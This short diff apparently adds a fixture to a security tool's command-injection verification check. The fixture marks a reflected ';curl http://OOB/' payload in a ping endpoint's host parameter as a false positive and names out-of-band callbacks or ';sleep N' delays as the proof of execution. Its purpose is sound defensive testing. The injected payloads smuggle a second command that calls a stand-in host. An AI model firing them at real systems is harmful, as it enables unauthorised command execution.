@@ -1,0 +1,8 @@
+$ GET /ping?host=127.0.0.1;curl http://OOB/
+
+HTTP/1.1 200 OK
+
+(the sink accepted the input)
+
+--- FP SHAPE ---
+The sink accepted the input but the shell metacharacters are only REFLECTED in the error page ('invalid host: 127.0.0.1;curl ...') -- the collaborator log is empty, no command ran. gauntlet (command-injection-verify): Execution proven, benignly. Evidence is an OOB interaction from the server (`;curl http://TOKEN.oob/` → attributable callback) OR a reproducible timing delay tracking `;sleep N` (controlled for jitter, multiple samples). Reflected metacharacters without an execution signal are NOT confirmation.
